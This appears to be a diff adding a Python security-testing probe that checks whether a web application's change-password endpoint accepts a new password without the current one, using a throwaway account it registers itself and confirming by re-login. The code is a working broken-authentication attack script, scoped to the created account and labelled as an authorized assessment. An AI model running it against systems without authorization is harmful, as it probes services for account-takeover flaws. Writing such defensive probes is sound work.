@@ -1,0 +1,173 @@
+#!/usr/bin/env python3
+"""Broken-authentication / account-takeover probe (change-password without current).
+
+A classic broken-auth flaw (OWASP Juice Shop "Change Password" challenge, and
+common in the wild): the change-password endpoint does not require the CURRENT
+password, so anyone with a live session — or a CSRF/XS-leak — can set a new one.
+
+This probe PROVES it end-to-end against a throwaway account it creates itself, so
+there is zero risk to real users and the result is a hard confirmation, not a
+heuristic:
+  1. Register a throwaway user (discovered register endpoint) and log in.
+  2. For each discovered change-password-shaped endpoint, call it supplying only
+     `new`+`repeat` (NO `current`/`currentPassword`), via GET and POST.
+  3. Re-login with the NEW password. If that succeeds, the password was changed
+     without the current one → confirmed account-takeover-grade broken auth.
+
+Discovery-driven endpoint selection; only touches the account it created. Emits
+the shared {findings,trace} shape. Bounded, in-scope only, never raises.
+"""
+from __future__ import annotations
+
+import argparse
+import json
+import re
+import secrets
+import sys
+import time
+from urllib.parse import urlparse, urlencode
+
+try:
+    import requests
+except Exception as e:  # pragma: no cover
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-auth-takeover-probe/1.0 (authorized assessment)"
+_TIMEOUT = 12
+_REG_HINT = re.compile(r"/(?:users?|register|signup|sign-up|sign_up)(?:/|$)", re.IGNORECASE)
+_CHPW_HINT = re.compile(r"(change[-_]?password|password[-_]?change|reset[-_]?password|"
+                        r"/password/?$|update[-_]?password)", re.IGNORECASE)
+_LOGIN_HINT = re.compile(r"(login|signin|sign-in|authenticate|session|/user/login)", re.IGNORECASE)
+_BEARER = ("token", "access_token", "accessToken", "jwt", "authentication")
+
+
+def _s():
+    s = requests.Session()
+    s.headers.update({"User-Agent": _UA, "Accept": "*/*", "Content-Type": "application/json"})
+    return s
+
+
+def _tok(body):
+    if not isinstance(body, dict):
+        return ""
+    for k in _BEARER:
+        v = body.get(k)
+        if isinstance(v, str) and v:
+            return v
+        if isinstance(v, dict):
+            for kk in _BEARER:
+                iv = v.get(kk)
+                if isinstance(iv, str) and iv:
+                    return iv
+    return ""
+
+
+def _json(r):
+    try:
+        return r.json()
+    except Exception:
+        return None
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--urls", default="")
+    ap.add_argument("--insecure", action="store_true")
+    args = ap.parse_args()
+    host = urlparse(args.target if "://" in args.target else "//" + args.target).hostname or args.target
+
+    urls, regs, logins, chpws = [], [], [], []
+    for u in args.urls.split(","):
+        u = u.strip().split("#")[0]
+        if not u.lower().startswith(("http://", "https://")):
+            continue
+        if (urlparse(u).hostname or "").lower() != host.lower():
+            continue
+        urls.append(u)
+        path = urlparse(u).path
+        if _CHPW_HINT.search(path):
+            chpws.append(u.split("?")[0])
+        elif _REG_HINT.search(path):
+            regs.append(u.split("?")[0])
+        if _LOGIN_HINT.search(path):
+            logins.append(u.split("?")[0])
+    if not chpws:
+        print(json.dumps({"findings": [], "trace": [], "note": "no change-password endpoint discovered"}))
+        return 0
+
+    sess = _s()
+    if args.insecure:
+        sess.verify = False
+    findings, trace = [], []
+
+    def req(method, url, budget=[1], **kw):
+        for _ in range(3):
+            try:
+                r = sess.request(method, url, timeout=_TIMEOUT, allow_redirects=False, **kw)
+                time.sleep(0.12)
+                return r
+            except Exception:
+                time.sleep(0.4)
+        return None
+
+    # 1. register + login a throwaway account
+    email = f"takeover{secrets.token_hex(5)}@test.local"
+    pw_old = f"Old!{secrets.token_hex(4)}"
+    pw_new = f"New!{secrets.token_hex(4)}"
+    registered = False
+    for r_url in (regs or []):
+        rr = req("POST", r_url, json={"email": email, "password": pw_old})
+        if rr is not None and rr.status_code in (200, 201):
+            registered = True
+            break
+    token = ""
+    for l_url in (logins or []):
+        lr = req("POST", l_url, json={"email": email, "password": pw_old})
+        if lr is not None and lr.status_code in (200, 201):
+            token = _tok(_json(lr))
+            if token:
+                break
+    if not (registered and token):
+        print(json.dumps({"findings": [], "trace": [{"note": "could not establish throwaway account",
+                          "registered": registered, "token": bool(token)}]}))
+        return 0
+    auth = {"Authorization": f"Bearer {token}"}
+
+    # 2. attempt change-password WITHOUT current, GET then POST
+    for cp in chpws[:4]:
+        for how in ("get_qs", "post_json"):
+            if how == "get_qs":
+                r = req("GET", cp + "?" + urlencode({"new": pw_new, "repeat": pw_new}), headers=auth)
+            else:
+                r = req("POST", cp, headers=auth, json={"new": pw_new, "repeat": pw_new,
+                                                        "newPassword": pw_new, "repeatPassword": pw_new})
+            st = r.status_code if r is not None else "ERR"
+            trace.append({"url": cp, "how": how, "status": st})
+            if r is None or r.status_code not in (200, 201, 204):
+                continue
+            # 3. PROVE it: log in with the NEW password
+            proven = False
+            for l_url in (logins or []):
+                vr = req("POST", l_url, json={"email": email, "password": pw_new})
+                if vr is not None and vr.status_code in (200, 201) and _tok(_json(vr)):
+                    proven = True
+                    break
+            if proven:
+                findings.append({
+                    "type": "password_change_without_current", "severity": "critical",
+                    "url": cp, "param": "current", "confirmed": True,
+                    "evidence": (f"changed password via {how} supplying only new+repeat "
+                                 f"(no current password); re-login with the new password "
+                                 f"succeeded — account-takeover-grade broken auth"),
+                })
+                print(json.dumps({"findings": findings, "trace": trace[:15]}))
+                return 0
+
+    print(json.dumps({"findings": findings, "trace": trace[:15]}))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
